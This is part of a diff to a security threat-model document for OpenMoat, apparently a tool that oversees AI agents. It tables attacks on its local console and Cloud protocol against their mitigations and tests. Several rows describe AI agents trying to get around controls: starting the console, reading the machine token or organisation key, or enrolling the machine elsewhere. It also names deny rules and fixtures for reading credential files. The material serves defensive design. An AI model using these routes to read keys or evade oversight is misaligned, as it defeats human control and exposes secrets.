+| CSRF, or a malicious page in another tab sending requests to the port (a form, an image, `fetch` with `no-cors`) | Only `GET` without a body is served, and nothing changes state; the token is never in a cookie, so a cross-site request carries none. A browser's `Origin` and `Sec-Fetch-Site` must say this server or none: another site's request is 403 even with a leaked token. No response carries `Access-Control-*`, so no other origin can read one | `api::tests::a_request_from_another_site_is_refused_even_with_the_token`, `only_a_get_without_a_body_is_served`, `every_response_carries_the_strict_headers_and_no_cookie_or_cors`; fuzz `api_request` (no 200 that the checks refuse) |
+| Token leakage: through an address kept in history, a log or a `Referer`; through the opener's command line, which every user of the machine can list (`ps`); through a cookie another local server receives | The link carries the token in its fragment, which browsers never send; the page removes it from the address and keeps it in the tab's `sessionStorage`. API requests send it only as `Authorization: Bearer`; a `token` in an API address is refused. `Referrer-Policy: no-referrer`. The browser is opened on an owner-only redirect file with its own random name in the state directory, removed after 30 seconds; no cookie is ever set. The token is 32 random bytes, compared in constant time, held only in memory and gone when the process stops | `api::tests::a_token_in_the_address_is_refused`, `every_api_path_needs_the_bearer_token`, `a_401_names_no_token_and_says_where_it_is`; `serve::tests::the_link_carries_the_token_in_its_fragment`; `serve::open::tests`; JS `readToken` tests; e2e (the 401s and the 400) |
+| Another local user, or a program of another user, connecting to the port | No token, no API answer; the console's files are public code and hold no data. The server binds 127.0.0.1 or `::1` only, and closes a connection from any other peer | `serve::tests::only_127_0_0_1_and_ipv6_loopback_are_listened_on`; e2e `serve_refuses_any_address_but_loopback_and_a_missing_terminal` |
+| An agent reaching the API: starting `serve` itself, or reading the link | `serve` refuses with an agent among its parent processes and without a terminal; the default policy's `kernel-self` rule denies `openmoat serve` to agents, by name, path and inside pty wrappers. The token is printed only to the person's terminal and handed to the browser through a file under `~/.moat`, which `kernel-self` denies to agents. A program running as the person outside an agent's sandbox could already read `~/.moat/audit.db` itself; the server adds no access for it | e2e `human_only::a_human_only_command_started_by_an_agent_is_refused` (`serve`, `serve --full-text --no-open`); the `kernel-self` attack fixtures of ADR-066 |
+| A replaced console script running with the token | The console is embedded in the binary at build time, not read from disk, so no file an agent could write is served as a script; `script-src 'self'` and `default-src 'none'` allow nothing else, and nothing is inlined as a `data:` address. Every value is rendered as text (§7, Console) | `openmoat-api` `build.rs` (embedding); `api::tests::every_response_carries_the_strict_headers_and_no_cookie_or_cors`; the console's `test/escaping.test.tsx` |
+| Full-text leakage: a command, a path or a server name on screen (a screen share, a browser extension, a shoulder) when the person did not ask for it | Metadata only by default, as Cloud: calls, sessions and MCP servers are keyed hashes under a key made for the run; the masked text, tool names and server names only with `--full-text`, which the person types. What the machine does not record (taint, usage, repositories) is `null`, not a zero | `views::tests::metadata_only_shows_no_call_text_path_or_server_name` (every endpoint), `full_text_shows_the_masked_call_and_the_names`, `hashes_are_keyed_by_the_run`; e2e `serve_full_text_shows_the_masked_calls` |
+| A forged held call shown as waiting | Only requests signed with this machine's approval key are listed, as `openmoat approvals listen` sends only those (`remote/pending.rs`); the console cannot answer one | `remote/pending.rs`; JS "refuses every change" |
+| A request head built to confuse the parser, or a parameter to exhaust it | `httparse`; heads up to 8 KiB, 5 seconds, 8 connections; a header that decides access or a parameter given twice is 400; every endpoint takes only its own parameters, each checked (ranges, verdicts, a limit of 1 to 200, a 200-character search, ids of a fixed shape); a page of decisions scans at most 5,000 events | `api::tests::unknown_paths_and_parameters_are_refused_before_anything_is_read`, `a_malformed_or_partial_head_is_refused_or_waited_for`; fuzz `api_request` |
+
+Open: answering a held call from the browser is not offered (ADR-157 decision 6); a
+browser extension with access to every page can read the page and its `sessionStorage`
+like any other site's, which `--full-text` off limits to metadata.
+
+## 8. The Cloud protocol
+
+OpenMoat Cloud is the optional control plane of ADR-148. The messages a machine may
+send to it, or read from it, are defined in the `openmoat-protocol` crate (ADR-152,
+[spec/protocol/README.md](../spec/protocol/README.md)).
+
+**Status:** the messages of v1.0 and v1.1, their checks and their tests exist.
+`openmoat cloud enrol`, `leave` and `status` and the Cloud sink of `openmoat audit
+deliver` are built ([§8.1](#81-the-cloud-client)); the Cloud approval channel and
+`openmoat team update --from <url>` are still to be built. The table below says what the <!-- check-facts: ignore (a planned flag, ADR-155) -->
+crate itself enforces; §8.1 what the client adds.
+
+Assets:
+
+| # | Asset |
+|---|---|
+| C1 | What agents did on a machine: command lines, paths, hosts, file contents and secrets, which the local audit log keeps and Cloud should not see by default |
+| C2 | The organisation key: the HMAC-SHA-256 key under which commands and sessions are hashed; with it, a guess can be tested against a hash |
+| C3 | Approvals of held calls: an answer that lets a held call run |
+| C4 | Team bundles: the team's rules, which a machine applies |
+| C5 | The machine's token and the enrolment device code, which authenticate a machine to Cloud |
+| C6 | The machine's own computer name, which enrolment sends |
+
+Attackers:
+
+- **A compromised Cloud:** it reads everything machines send, and sends any message to
+  them.
+- **A network attacker** between a machine and Cloud.
+- **A malicious administrator of the organisation:** they hold the organisation key and
+  the team's signing key, and may be an allowed approver.
+- **A replayer:** someone who sends a real approval answer again, or for another call.
+- **A downgrader:** someone who sends or asks for an older or unknown protocol version.
+
+| Attack | What the crate enforces | Proved by | Still open |
+|---|---|---|---|
+| A compromised Cloud reads what agents did (C1) | A metadata-only event holds no text. The command and the session are a `CommandHash` and a `SessionHash`, which a sender can make only by HMAC under the organisation key. The agent is an `AgentId`, built only from a `&'static str` (the host specs' ids). The rest are enums, numbers and rule ids. Every object refuses unknown fields (`deny_unknown_fields`). Full text is built only through a `Mask` | `src/tests/metadata.rs`: `a_metadata_only_batch_carries_no_text_of_any_call` (ten action shapes carrying a token, a path and a host), `a_metadata_event_with_a_text_field_is_refused`, `text_does_not_fit_any_metadata_value`; `src/tests/shapes.rs`; the `protocol_messages` fuzz target's metadata check | Rule ids come from the policy, so a rule a person or team named after a host or path sends that name. Equal commands hash equal, so Cloud learns that two machines ran the same command. Full text is opt-in per machine, through a pinned `delivery.yaml` and `doctor --accept`: that setting and the `Mask` over the audit log's masking are still to be built ([spec: Open items](../spec/protocol/README.md#open-items)) |
+| A compromised Cloud tests guesses against the hashes (C2) | The hashes are HMAC-SHA-256 under an `OrgKey`. `OrgKey` never shows its bytes: there is no accessor, and its `Debug` prints `OrgKey(..)`. Commands and sessions are hashed under separate domain prefixes | `keyed_hashes_group_equal_calls_and_need_the_key` | Anyone holding the key can test guesses, and every enrolled machine holds it. For a `cloud_held` organisation (Personal, Teams; ADR-156) Cloud holds it too, encrypted; see §8.1. Rotating the key makes old and new hashes incomparable |
+| A compromised Cloud forges or redirects an approval (C3) | An answer names the request id and the call digest, and `ApprovalAnswer::answers` / `for_request` accept it only for the request with both. A request carries no verdict, so a `deny` is never sent for approval | `an_answer_is_bound_to_the_request_and_its_digest` | The approver allowlist, the rule check, the signed record under the machine's approval key, the expiry and use-once are ADR-078's checks on the machine. They exist for the Telegram channel; the Cloud channel that would apply them to Cloud's answers is still to be built |
+| A replayed approval (C3) | An answer for another request id, or for another call under the same id, does not answer the request | `an_answer_is_bound_to_the_request_and_its_digest` | Use-once and expiry are the machine's replay store and the guard's checks (ADR-078), not this crate's; the Cloud channel must apply them as the Telegram channel does |
+| A compromised Cloud widens a machine through a team bundle (C4) | The descriptor names only files inside the bundle: a `BundlePath` is relative, with no `..`, no leading `/` and no `\`, and ends in `.yaml` or `.sig`. The descriptor is not trusted: the manifest's signature and digests decide | `every_check_accepts_what_its_pattern_matches` and `no_identifier_takes_a_path_a_host_name_or_a_command` (`src/tests/shapes.rs`); the fuzz target's round trip of `TeamBundleDescriptor` | Signature, digests, serial and never-widen are `openmoat team update`'s checks (ADR-119); the `--from <url>` fetch and its ADR (ADR-148 §4.4) are still to be written |
+| A malicious organisation administrator | None beyond the above: the administrator is inside the organisation's trust | — | They can test guesses against their own machines' hashes, sign a bundle (which still only narrows, ADR-119), and approve as an allowed approver. They cannot turn on full text or enrol a machine: both need a person at that machine (ADR-152 decisions 5 and 6), once those commands exist |
+| A compromised Cloud sends malformed messages | Every message is read through types with fixed-shape strings and closed objects. A value of the wrong shape is refused, and a shaped string's error never repeats the refused text | `a_rejected_value_is_not_echoed_in_the_error`; the `protocol_messages` fuzz target (an approval answer, a team bundle descriptor, the enrolment answers and the witness text must never panic, and must write back to the same value) | — |
+| A downgraded or unknown protocol version | `v` is read before the body (`Version::check_message`). A receiver reads its own minor version and the one before it. Another major version is refused, and so is a sender more than one minor version behind or ahead (`Version::accepts`, `negotiate`) | `src/tests/version.rs` | A downgrade by one minor version is allowed by design, and v1.0 has no older minor version. The version is not signed: its integrity is the transport's |
+| A network attacker reads or changes messages (C1–C5) | None: the crate opens no connection | — | TLS and certificate checks are the transport's. The Cloud sink is to use the same verified `POST` as live delivery (`openmoat-proxy`'s `Poster`, ADR-081), and it is still to be built |
+| Device-code phishing: someone sends the person the code of a sign-in they started for their own machine, so the person enrols the attacker's machine into the organisation (C5) | `EnrolStart` may carry the machine's own computer name (`hostname`, a `MachineName`), for the consent page to show next to the code. A `MachineName` is 1 to 63 lowercase letters, digits, `-` and `.`, lower-cased by the machine; a shaped string's error never repeats the refused text | `the_computer_name_is_lower_cased_and_shaped`; the `enrol-start` example's round trip | The consent page is Cloud's, and still to be built. The name helps only a person who reads it, and an attacker can give their own machine a name like the victim's |
+| The computer name reveals more than it should (C6) | It is the one host name that leaves the machine, and only in `EnrolStart`, never in an event, inventory, approval or bundle message. It names the machine itself, never a host an agent connects to | `the_computer_name_is_carried_by_the_enrolment_start_alone` (only the `enrol-start` schema carries it) | A person's computer name may hold their own name (`alices-macbook`), which Cloud then stores. It is optional in the message, but whether `openmoat cloud enrol` will always send it is that command's decision, still to be built. A rename reaches Cloud only with the next enrolment ([spec: Open items](../spec/protocol/README.md#open-items)) |
+| The machine token or device code leaks into output (C5) | `MachineToken` and `DeviceCode` print no part of their value in `Debug` | `the_machine_token_and_device_code_never_show_in_debug_output` | Storing the token owner-only, out of agents' reach, and revoking it from the console are still to be built (ADR-152 decision 6) |
+
+Witness requests and answers are C2SP `tlog-witness` text, and carry no event of the
+log: only sizes, proof hashes and the signed checkpoint (ADR-142). A forged or rewritten
+log is caught against the machine's own checkpoints, as for any witness.
+
+### 8.1 The Cloud client
+
+`openmoat cloud enrol <org>` signs a machine in with the device-code flow, keeps the
+machine token and the organisation key owner-only in `~/.moat/delivery/`, and writes a
+Cloud sink into `delivery.yaml` with metadata only and `share: []`. `openmoat audit
+deliver` sends that sink `DecisionBatch`es once a person accepted the file: with
+`openmoat doctor --accept`, or, enrolled with `--pair` from Cloud's onboarding page, by
+approving there, after which the command accepts the sink it wrote (ADR-163). `openmoat
+cloud leave` sends `machine-leave` and removes the sink, the token and the key. Tests
+named below are in `crates/openmoat-cli` unless they name another crate; `e2e::cloud`
+is `tests/e2e/cloud.rs`.
+
+| Attack | What limits it | Proved by | Still open |
+|---|---|---|---|
+| An agent reads the machine token or the organisation key (C2, C5) | Both are files under `~/.moat/delivery/`, written owner-only (`0600` in a `0700` directory; the state directory's access list on Windows, ADR-083), which `kernel-self` denies agents to read (`~/.moat/delivery/**`). No command prints either: the token's and the key's `Debug` show nothing, and the batch masks the token's every form | `e2e::cloud::enrol_accept_send_and_leave` (modes, and neither value in any output or batch); the `kernel-self` read fixtures of `~/.moat/delivery/` | An agent outside every hook and sandbox runs with the person's rights and can read any file they can (§5) |
+| An agent enrols the machine in its own organisation, or leaves the person's (C1) | `cloud enrol` and `cloud leave` refuse without a terminal or with an agent among their parents (AGENTS §7), and the default policy denies both to agents by name and by path, bare or under a terminal wrapper (`kernel-self`). Enrolling only writes a sink: nothing is sent until a person runs `openmoat doctor --accept`, which asks for the possession code when the gate is on (ADR-117), or, with `--pair`, until the person approves on Cloud's onboarding page, after which the command accepts its own sink; both checks run before any request, with or without `--pair` (ADR-163) | `e2e::human_only::a_human_only_command_started_by_an_agent_is_refused`; `e2e::cloud::enrol_and_leave_refuse_without_a_terminal` (both with `--pair` too); conformance `T9-agent-enrols-the-machine-in-cloud`, `T9-agent-enrols-in-cloud-by-path`, `T9-agent-leaves-cloud-as-moat`, `T9-agent-leaves-cloud-by-path`, `T9-script-wraps-openmoat-cloud-enrol`, `T9-tmux-quoted-openmoat-cloud-leave` | — |
+| A phishing code: someone sends the person a code of a sign-in they started (C5) | The terminal shows the code and this computer's name, and asks the person to check that the browser shows both; `EnrolStart` sends the name for the consent page. Cloud's answer must name the organisation the person typed, or the token is revoked and nothing is kept. The privacy screen asks again before anything is kept | `e2e::cloud::enrol_accept_send_and_leave` (the screen's lines); `cloud::tests` | The consent page is Cloud's. A person who confirms a code without reading it still enrols the attacker's machine; the attacker's machine then sends the attacker's own events, not this machine's |
+| A downgrade to 1.0 (C1) | The version Cloud wrote at enrolment is kept; every batch is limited to the sink's `share:` and then written for that version, so a 1.0 Cloud receives none of 1.1's fields; `machine-leave` is not sent to a 1.0 Cloud, and the person is told to revoke the token in the console. A Cloud more than one minor version away is refused | `openmoat-protocol`: `tests::v1_1::a_1_1_sender_writes_a_1_0_receiver_none_of_the_additions`, `the_inventory_and_an_approval_request_are_written_for_1_0_too`, `the_share_list_is_checked` | A Cloud that claims 1.0 receives less, never more |
+| A malicious endpoint: Cloud answers with another organisation, an endless `pending`, a huge interval, a malformed body, or a new `api` address (C1, C5) | Every answer is read version first, then only the fields its type defines; a shaped string's error never repeats it. Polling stops at the codes' expiry, never later than 30 minutes, waits at least a second, and backs off up to a minute on failures. The sink sends to the address the person named (`--api`, else `OPENMOAT_CLOUD_API`, which only `cloud enrol` reads and only a person at a terminal runs; https only; plain http to this machine only in a debug build), never to the `api` Cloud names. A page address Cloud sends is `https://`, or plain `http://` to this machine only (`localhost`, `127.0.0.1`, `[::1]`: a Cloud a developer runs locally); no other host can follow the loopback name. The sign-in page opens through the platform's opener as one argument, never a shell | `cloud::tests::expiry_stops_the_poll_whether_cloud_says_so_or_not`, `slow_down_keeps_the_longer_interval_for_every_later_poll`, `failures_back_off_and_a_refusal_stops`, `the_api_is_https_and_paths_follow_its_own`, `the_api_is_the_flag_else_the_environment_else_the_default`, `a_local_cloud_page_is_plain_http_to_this_machine_only`; `openmoat-protocol`: `tests::shapes::every_check_accepts_what_its_pattern_matches`; `e2e::cloud::a_refused_or_expired_sign_in_changes_nothing`; the `cloud_client` fuzz target | A Cloud the person chose can still record what the machine sends it: the metadata only, by default |
+| The sink sends more than `share:` allows (C1) | `share:` is parsed into closed groups (an unknown or repeated group, or `share_names` without `identities`, is refused, and the file then sends nothing). The batch is built from `openmoat-protocol` types and passed through `Limit::limit` with the sink's groups before it is written; a `DisplayName` can be built only with the proof `Share::parse` makes when `share_names: true`. `delivery.yaml` is pinned: turning a group on needs `doctor --accept` | `openmoat-protocol`: `tests::v1_1::each_group_off_takes_out_only_what_it_adds`, `with_every_group_on_and_names_off_no_text_of_a_call_leaves`, `only_the_share_setting_makes_names_shareable`; `e2e::cloud::enrol_accept_send_and_leave` (the batch carries no path, session id, token or key); the `cloud_client` fuzz target (`share:`) `doctor --accept` names each group a change turns on or off, and `share_names` and `full_text`, before it re-pins, against the copy of `delivery.yaml` the last re-pin kept (`commands::doctor::cloud_share` tests, `e2e::cloud::enrol_accept_send_and_leave`); it names them, it does not ask about them separately. The readers that fill the v1.1 groups (sessions, usage, taint, identities) are not built, so no group adds anything yet |
+| A compromised Cloud with access to its key-management service tests guesses against command and session hashes (C2), `cloud_held` only | Personal and Teams organisations' keys are made by Cloud, kept encrypted at rest under a KMS key whose policy lets only the enrolment endpoint decrypt it, never used by any service, and sent only in the answer to a confirmed device-code sign-in over TLS (ADR-156). The privacy screen says, before anything is kept, that Cloud holds the key. `--org-key`, or an administrator's system file, wins over Cloud's key | `openmoat-protocol`: `tests::v1_1::the_enrolment_answer_says_who_holds_the_key` (the key never in `Debug`); `cloud::tests::the_organisation_key_comes_from_the_override_the_system_file_or_cloud`; `commands::cloud::tests::the_screens_follow_the_sign_in` (the line, and the key never shown) | Whoever controls Cloud and its KMS can decrypt the key and hash guessed commands. Business and Enterprise (`customer_held`) avoid it: Cloud never has the key |
+| A `customer_held` key is missing, readable by others, or planted (C2) | The machine reads it only from `--org-key` or the fixed system path (`/Library/Application Support/OpenMoat/org.key`, `/etc/openmoat/org.key`, `C:\ProgramData\OpenMoat\org.key`); on Unix the file must be owner-only in a folder no one else may write. Without it, enrolment stops with the fix and revokes the token. `kernel-self` denies agents reading the macOS and Linux system paths; on Windows `org-key-windows` denies reading or writing `C:\ProgramData\OpenMoat\` (`hook_only`, ADR-034: `kernel-self`'s reads become the OS sandboxes' rules, which take Unix paths only), with `\` or `/`, any drive-letter case and, where file names ignore case, any case; a line naming it through `$env:ProgramData` or `%ProgramData%` needs review | `cloud::tests::the_organisation_key_comes_from_the_override_the_system_file_or_cloud` (a file readable by others is refused); `commands::cloud::tests::a_company_key_must_be_on_the_machine`; `e2e::cloud::a_company_key_is_read_from_the_system_file_or_refused`; conformance `T9-read-system-org-key-macos`, `T9-cat-system-org-key-linux`, `T9-read-cloud-org-key-copy`, `T9-read-system-org-key-windows`, `T9-read-system-org-key-windows-backslashes`, `T9-read-system-org-key-windows-other-case`, `T9-cat-system-org-key-windows`, `T9-get-content-system-org-key-windows`, `T9-copy-system-org-key-folder-windows`, `T9-replace-system-org-key-windows`, `T9-get-content-org-key-through-env-programdata`, `T9-type-org-key-through-percent-programdata` | Writing the system paths needs administrator rights, which an attacker with them uses for worse. On Windows there is no mode check, and the rule is the hook's alone: a program a sandboxed command starts (not a command naming the path) can read the key unless the administrator's access list keeps it from the person's account |
+| A pairing code is read from shell history or the screen and reused (C5) | `openmoat cloud enrol <org> --pair <code>` (ADR-163) puts the code in the shell's history. Cloud makes it for the person signed in to the onboarding page; it works once, for ten minutes, and the first `EnrolStart` that names it uses it up. A start with a used, unknown or expired code is refused, and the terminal says so; the code's `Debug` output shows nothing | `openmoat-protocol`: `tests::metadata::the_pairing_code_is_optional_shaped_and_never_shown`; `commands::cloud::tests::pair::a_refused_or_expired_pairing_keeps_nothing`; `e2e::cloud::pair::a_bad_or_expired_pairing_code_keeps_nothing`; the `cloud_client` fuzz target | One use and the expiry are Cloud's to enforce; a code read within its ten minutes, before the person runs it, enrols the reader's machine into the person's workspace, where the page shows that machine's name before anyone approves |
+| Someone gets the person to run their `--pair` command, joining the person's machine to the other's workspace (C5) | The same class as running any command someone else supplied. The command still refuses without a terminal or under an agent, sends metadata only (`share: []`, full text off, fixed by the CLI, not by Cloud), names the workspace it connected to, and `openmoat cloud leave` undoes it | `commands::cloud::tests::pair::a_paired_enrolment_sends_the_code_asks_nothing_and_accepts_the_sink_alone` (the screen names the workspace); `e2e::cloud::pair::a_paired_enrolment_sends_at_once` (the sink is `share: []`, full text off; the batch carries no path, session id, token or key) | Until the person notices, that workspace receives the machine's metadata: agents, tool kinds, verdicts, rule ids, times and keyed hashes |
+| Enrolling with `--pair` accepts more than the sink (C1) | Without a `y` and without `doctor --accept`, the command accepts one change: it re-pins `delivery.yaml` only when the file matched its pin before enrolment, only to the exact bytes it wrote (read back, refused if changed), and no other file; drift in the policy, a hook file or anything else stays drift, and the terminal says `openmoat doctor` has other changes to review. It asks for the possession code first when the gate is on (ADR-117) and records the re-pin in the ledger. An agent cannot reach it: the terminal and agent checks run before any request | `integrity::absent::tests::a_written_state_file_is_pinned_alone_and_only_as_written`; `commands::cloud::tests::pair::a_paired_enrolment_sends_the_code_asks_nothing_and_accepts_the_sink_alone`, `a_delivery_file_with_changes_no_one_accepted_is_left_for_doctor`, `without_a_pairing_code_the_question_stays_and_nothing_is_accepted`; `e2e::cloud::pair::a_paired_enrolment_sends_at_once` | A Cloud that answers `enrolled` without its person's approval starts metadata delivery to itself for a machine whose person ran its `--pair` command; the sink it gets is the CLI's, metadata only |
+| Leaving accepts other changes on the way out (C1) | `cloud leave` re-pins `delivery.yaml` only when it matched its pin before; a file with other changes no one accepted is left for `doctor --accept`, and the person is told | `e2e::cloud::enrol_accept_send_and_leave` | — |
+| `cloud status --check` sends the token somewhere else, or prints it (C2) | It sends the token only to the API recorded at enrolment (never `OPENMOAT_CLOUD_API` or a flag), in the `Authorization` header of one request with no body, and reads only the status: `2xx` accepted, `401` refused. The output names the answer, never the token | `commands::cloud::tests::status_check_asks_cloud_about_the_token_and_says_what_it_answered` | An agent may run it (it changes nothing); it learns only whether Cloud accepts the token |
+| Cloud cannot be reached when the person leaves (C5) | Everything local is removed anyway, and the person is told the token stays valid until someone revokes it in the console | `cloud::tests` (the fake's failing leave) | The token stays valid at Cloud until revoked there |
